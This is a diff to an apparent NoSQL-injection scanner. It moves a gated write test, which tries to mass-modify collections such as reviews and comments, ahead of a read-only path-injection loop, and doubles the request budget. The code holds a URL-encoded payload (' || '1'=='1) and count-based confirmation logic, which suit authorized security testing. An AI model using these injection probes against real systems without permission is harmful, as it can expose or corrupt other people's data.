@@ -124,7 +124,7 @@ def main() -> int:
     sess = _session(_redis_any_cookie(os.environ.get("VAPT_RUN_ID", "").strip()))
     if args.insecure:
         sess.verify = False
-    budget = [80]
+    budget = [160]
     findings, trace, seen = [], [], set()
 
     urls = []
@@ -133,34 +133,15 @@ def main() -> int:
         if u.lower().startswith(("http://", "https://")) and (urlparse(u).hostname or "").lower() == host.lower():
             urls.append(u)
 
-    # ---- PATH operator injection (read-only) ----
-    for u in urls[:50]:
-        p = urlparse(u.split("?")[0])
-        segs = [s for s in p.path.split("/") if s]
-        if len(segs) < 2 or not _ID_SEG.match(segs[-1]):
-            continue
-        base = f"{p.scheme}://{p.netloc}"
-        root = base + "/" + "/".join(segs[:-1])
-        key = ("path", root)
-        if key in seen:
-            continue
-        seen.add(key)
-        rb = _req(sess, "GET", f"{root}/{secrets.token_hex(4)}", budget)   # non-matching
-        ri = _req(sess, "GET", f"{root}/" + "%27%20%7C%7C%20%271%27%3D%3D%271", budget)  # ' || '1'=='1
-        if rb is None or ri is None:
-            continue
-        cb, ci = _count(_json(rb)), _count(_json(ri))
-        trace.append({"url": root, "baseline_status": rb.status_code,
-                      "inj_status": ri.status_code, "baseline_n": cb, "inj_n": ci})
-        if ri.status_code == 200 and cb is not None and ci is not None and ci > max(cb, 0):
-            findings.append({
-                "type": "nosql_injection", "severity": "high", "url": f"{root}/<id>",
-                "param": "path-id", "confirmed": True,
-                "evidence": (f"path operator injection broadened results "
-                             f"(baseline id returned {cb}, operator returned {ci})"),
-            })
-
-    # ---- BODY selector injection (mass effect) — write, gated ----
+    # ---- BODY selector injection (mass effect) — write, gated. Run FIRST ----
+    # This is the critical confirm (mass-modify), so it must not be starved by
+    # the read-only PATH loop below. Run ad173bd6 regressed exactly that way:
+    # the PATH loop burned the whole budget and the synthesized
+    # /rest/products/reviews (29-doc NoSQL) was never reached. We now (1) derive
+    # roots from the FULL url list (not urls[:50] — /rest/products sat at pos 69),
+    # (2) try the highest-signal nouns (reviews, comments) across ALL roots before
+    # any single root's full wordlist, and (3) reserve the first slice of the
+    # budget for this write test.
     if args.mode == "read_write":
         # Candidate set: discovered URLs already ending in a mutable collection
         # word, PLUS synthesized <root>/<mutable-word> under discovered REST
@@ -172,32 +153,40 @@ def main() -> int:
         # emitted only on a confirmed affected-row delta.
         _MUTABLE_WORDS = ("reviews", "comments", "ratings", "feedbacks",
                           "messages", "notes", "posts", "entries")
-        body_targets: list[str] = []
+        _discovered_mutable: list[str] = []
         _roots: list[str] = []
-        for u in urls[:50]:
+        for u in urls:                      # FULL list: roots cost no requests
             p = urlparse(u.split("?")[0])
             segs = [s for s in p.path.split("/") if s]
             if segs and _MUTABLE.search(segs[-1]):
-                body_targets.append(u.split("?")[0])
+                _discovered_mutable.append(u.split("?")[0])
             # collect api/rest roots for expansion. A Mongo sub-collection like
             # products/reviews hangs off the PARENT resource via a templated
             # products/${id}/reviews path that discovery captures only as
             # /rest/products or /rest/products/search — so emit every prefix
-            # (depth 2..3) as a root, not just the full path. This yields
-            # /rest/products from a discovered /rest/products/search, which the
-            # 2026-12-20 run needed to reach /rest/products/reviews. Prefixes of
-            # the discovered path only — still convention-based, no app path.
+            # (depth 2..3) as a root, not just the full path. Prefixes of the
+            # discovered path only — still convention-based, no app path.
             if segs and segs[0].lower() in ("api", "rest"):
                 rsegs = segs[:-1] if _ID_SEG.match(segs[-1]) else segs
                 for _depth in range(2, min(len(rsegs), 3) + 1):
                     _roots.append(
                         f"{p.scheme}://{p.netloc}/" + "/".join(rsegs[:_depth]))
-        for root in list(dict.fromkeys(_roots))[:12]:
-            for w in _MUTABLE_WORDS:
+        _roots = list(dict.fromkeys(_roots))[:20]
+        # Interleave word-OUTER so <root>/reviews is tried for every root before
+        # any <root>/comments — the real sink is reached early regardless of how
+        # many roots the discovery produced.
+        body_targets: list[str] = list(dict.fromkeys(_discovered_mutable))
+        for w in _MUTABLE_WORDS:
+            for root in _roots:
                 cand = f"{root}/{w}"
                 if cand not in body_targets:
                     body_targets.append(cand)
-        for u in list(dict.fromkeys(body_targets))[:60]:
+        # Reserve budget: the write test may use up to 130 of the 160 units; the
+        # remaining 30+ are kept for the read-only PATH loop below.
+        _body_floor = 30
+        for u in body_targets[:80]:
+            if budget[0] <= _body_floor:
+                break
             p = urlparse(u.split("?")[0])
             segs = [s for s in p.path.split("/") if s]
             if not segs or not _MUTABLE.search(segs[-1]):
@@ -226,8 +215,37 @@ def main() -> int:
                                  f"NoSQL mass-assignment/update"),
                 })
 
+    # ---- PATH operator injection (read-only) — runs with the remaining budget ----
+    for u in urls[:50]:
+        if budget[0] <= 0:
+            break
+        p = urlparse(u.split("?")[0])
+        segs = [s for s in p.path.split("/") if s]
+        if len(segs) < 2 or not _ID_SEG.match(segs[-1]):
+            continue
+        base = f"{p.scheme}://{p.netloc}"
+        root = base + "/" + "/".join(segs[:-1])
+        key = ("path", root)
+        if key in seen:
+            continue
+        seen.add(key)
+        rb = _req(sess, "GET", f"{root}/{secrets.token_hex(4)}", budget)   # non-matching
+        ri = _req(sess, "GET", f"{root}/" + "%27%20%7C%7C%20%271%27%3D%3D%271", budget)  # ' || '1'=='1
+        if rb is None or ri is None:
+            continue
+        cb, ci = _count(_json(rb)), _count(_json(ri))
+        trace.append({"url": root, "baseline_status": rb.status_code,
+                      "inj_status": ri.status_code, "baseline_n": cb, "inj_n": ci})
+        if ri.status_code == 200 and cb is not None and ci is not None and ci > max(cb, 0):
+            findings.append({
+                "type": "nosql_injection", "severity": "high", "url": f"{root}/<id>",
+                "param": "path-id", "confirmed": True,
+                "evidence": (f"path operator injection broadened results "
+                             f"(baseline id returned {cb}, operator returned {ci})"),
+            })
+
     print(json.dumps({"findings": findings, "trace": trace[:20],
-                      "budget_used": 80 - budget[0], "urls": len(urls)}))
+                      "budget_used": 160 - budget[0], "urls": len(urls)}))
     return 0
 
 
